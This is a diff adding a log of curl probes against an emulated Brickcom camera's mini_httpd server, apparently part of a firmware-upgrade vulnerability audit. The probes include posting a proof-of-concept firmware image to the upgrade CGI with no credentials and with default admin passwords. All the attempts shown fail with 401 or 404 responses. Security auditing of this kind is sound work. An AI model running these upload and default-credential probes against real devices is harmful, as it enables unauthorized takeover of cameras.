@@ -1,0 +1,174 @@
+=== 2026-12-29T06:33:04+08:00 ===
+# GET / without credentials
+$ curl -q --noproxy '*' -sS -i --raw --connect-timeout 3 --max-time 6 -H 'Host: 192.168.1.245' -X GET http://127.0.0.1:37093/
+HTTP/1.1 401 Unauthorized
+Server: mini_httpd
+Cache-Control: no-cache,no-store
+WWW-Authenticate: Basic realm=""
+Content-Type: text/html; charset=%s
+Connection: close
+
+<HTML>
+<HEAD><TITLE>401 Unauthorized</TITLE></HEAD>
+<BODY BGCOLOR="#cc9999" TEXT="#000000" LINK="#2020ff" VLINK="#4040cc">
+<H4>401 Unauthorized</H4>
+Authorization required.
+
+[curl exit=0]
+
+=== 2026-12-29T06:33:04+08:00 ===
+# GET web upgrade page without credentials
+$ curl -q --noproxy '*' -sS -i --raw --connect-timeout 3 --max-time 6 -H 'Host: 192.168.1.245' -X GET http://127.0.0.1:37093/firmware_upgrade_config.html
+HTTP/1.1 401 Unauthorized
+Server: mini_httpd
+Cache-Control: no-cache,no-store
+WWW-Authenticate: Basic realm=""
+Content-Type: text/html; charset=%s
+Connection: close
+
+<HTML>
+<HEAD><TITLE>401 Unauthorized</TITLE></HEAD>
+<BODY BGCOLOR="#cc9999" TEXT="#000000" LINK="#2020ff" VLINK="#4040cc">
+<H4>401 Unauthorized</H4>
+Authorization required.
+
+[curl exit=0]
+
+=== 2026-12-29T06:33:04+08:00 ===
+# GET a non-existing file without credentials
+$ curl -q --noproxy '*' -sS -i --raw --connect-timeout 3 --max-time 6 -H 'Host: 192.168.1.245' -X GET http://127.0.0.1:37093/does_not_exist.html
+HTTP/1.1 404 Not Found
+Server: mini_httpd
+Cache-Control: no-cache,no-store
+Content-Type: text/html; charset=%s
+Connection: close
+
+<HTML>
+<HEAD><TITLE>404 Not Found</TITLE></HEAD>
+<BODY BGCOLOR="#cc9999" TEXT="#000000" LINK="#2020ff" VLINK="#4040cc">
+<H4>404 Not Found</H4>
+File not found.
+
+[curl exit=0]
+
+=== 2026-12-29T06:33:04+08:00 ===
+# GET the upgrade CGI without credentials
+$ curl -q --noproxy '*' -sS -i --raw --connect-timeout 3 --max-time 6 -H 'Host: 192.168.1.245' -X GET http://127.0.0.1:37093/cgi-bin/upgradeFirmware.cgi
+HTTP/1.1 404 Not Found
+Server: mini_httpd
+Cache-Control: no-cache,no-store
+Content-Type: text/html; charset=%s
+Connection: close
+
+<HTML>
+<HEAD><TITLE>404 Not Found</TITLE></HEAD>
+<BODY BGCOLOR="#cc9999" TEXT="#000000" LINK="#2020ff" VLINK="#4040cc">
+<H4>404 Not Found</H4>
+File not found.
+
+[curl exit=0]
+
+=== 2026-12-29T06:33:04+08:00 ===
+# multipart POST of poc_fw.img to the upgrade CGI without credentials
+$ curl -q --noproxy '*' -sS -i --raw --connect-timeout 3 --max-time 6 -H 'Host: 192.168.1.245' -X POST -F 'file=@~/FirmwareUpdateAudit/cve_reports/Brickcom/v6_Series_Cameras__B06-04/_work/poc/poc_fw.img;filename=poc_fw.img' http://127.0.0.1:37093/cgi-bin/upgradeFirmware.cgi
+HTTP/1.1 404 Not Found
+Server: mini_httpd
+Cache-Control: no-cache,no-store
+Content-Type: text/html; charset=%s
+Connection: close
+
+<HTML>
+<HEAD><TITLE>404 Not Found</TITLE></HEAD>
+<BODY BGCOLOR="#cc9999" TEXT="#000000" LINK="#2020ff" VLINK="#4040cc">
+<H4>404 Not Found</H4>
+File not found.
+
+[curl exit=0]
+
+=== 2026-12-29T06:33:04+08:00 ===
+# same POST, credentials admin/admin
+$ curl -q --noproxy '*' -sS -i --raw --connect-timeout 3 --max-time 6 -H 'Host: 192.168.1.245' -X POST -u admin:admin -F 'file=@~/FirmwareUpdateAudit/cve_reports/Brickcom/v6_Series_Cameras__B06-04/_work/poc/poc_fw.img;filename=poc_fw.img' http://127.0.0.1:37093/cgi-bin/upgradeFirmware.cgi
+HTTP/1.1 404 Not Found
+Server: mini_httpd
+Cache-Control: no-cache,no-store
+Content-Type: text/html; charset=%s
+Connection: close
+
+<HTML>
+<HEAD><TITLE>404 Not Found</TITLE></HEAD>
+<BODY BGCOLOR="#cc9999" TEXT="#000000" LINK="#2020ff" VLINK="#4040cc">
+<H4>404 Not Found</H4>
+File not found.
+
+[curl exit=0]
+
+=== 2026-12-29T06:33:04+08:00 ===
+# same POST, credentials admin/password
+$ curl -q --noproxy '*' -sS -i --raw --connect-timeout 3 --max-time 6 -H 'Host: 192.168.1.245' -X POST -u admin:password -F 'file=@~/FirmwareUpdateAudit/cve_reports/Brickcom/v6_Series_Cameras__B06-04/_work/poc/poc_fw.img;filename=poc_fw.img' http://127.0.0.1:37093/cgi-bin/upgradeFirmware.cgi
+HTTP/1.1 404 Not Found
+Server: mini_httpd
+Cache-Control: no-cache,no-store
+Content-Type: text/html; charset=%s
+Connection: close
+
+<HTML>
+<HEAD><TITLE>404 Not Found</TITLE></HEAD>
+<BODY BGCOLOR="#cc9999" TEXT="#000000" LINK="#2020ff" VLINK="#4040cc">
+<H4>404 Not Found</H4>
+File not found.
+
+[curl exit=0]
+
+=== 2026-12-29T06:33:04+08:00 ===
+# GET /upgradeFirmware.cgi (root, name mini_httpd special-cases) without credentials
+$ curl -q --noproxy '*' -sS -i --raw --connect-timeout 3 --max-time 6 -H 'Host: 192.168.1.245' -X GET http://127.0.0.1:37093/upgradeFirmware.cgi
+HTTP/1.1 401 Unauthorized
+Server: mini_httpd
+Cache-Control: no-cache,no-store
+WWW-Authenticate: Basic realm=""
+Content-Type: text/html; charset=%s
+Connection: close
+
+<HTML>
+<HEAD><TITLE>401 Unauthorized</TITLE></HEAD>
+<BODY BGCOLOR="#cc9999" TEXT="#000000" LINK="#2020ff" VLINK="#4040cc">
+<H4>401 Unauthorized</H4>
+Authorization required.
+
+[curl exit=0]
+
+=== 2026-12-29T06:33:04+08:00 ===
+# multipart POST to /upgradeFirmware.cgi without credentials
+$ curl -q --noproxy '*' -sS -i --raw --connect-timeout 3 --max-time 6 -H 'Host: 192.168.1.245' -X POST -F 'file=@~/FirmwareUpdateAudit/cve_reports/Brickcom/v6_Series_Cameras__B06-04/_work/poc/poc_fw.img;filename=poc_fw.img' http://127.0.0.1:37093/upgradeFirmware.cgi
+HTTP/1.1 401 Unauthorized
+Server: mini_httpd
+Cache-Control: no-cache,no-store
+WWW-Authenticate: Basic realm=""
+Content-Type: text/html; charset=%s
+Connection: close
+
+<HTML>
+<HEAD><TITLE>401 Unauthorized</TITLE></HEAD>
+<BODY BGCOLOR="#cc9999" TEXT="#000000" LINK="#2020ff" VLINK="#4040cc">
+<H4>401 Unauthorized</H4>
+Authorization required.
+
+[curl exit=0]
+
+=== 2026-12-29T06:33:04+08:00 ===
+# GET /cgi-bin/ directory without credentials
+$ curl -q --noproxy '*' -sS -i --raw --connect-timeout 3 --max-time 6 -H 'Host: 192.168.1.245' -X GET http://127.0.0.1:37093/cgi-bin/
+HTTP/1.1 404 Not Found
+Server: mini_httpd
+Cache-Control: no-cache,no-store
+Content-Type: text/html; charset=%s
+Connection: close
+
+<HTML>
+<HEAD><TITLE>404 Not Found</TITLE></HEAD>
+<BODY BGCOLOR="#cc9999" TEXT="#000000" LINK="#2020ff" VLINK="#4040cc">
+<H4>404 Not Found</H4>
+File not found.
+
+[curl exit=0]
+
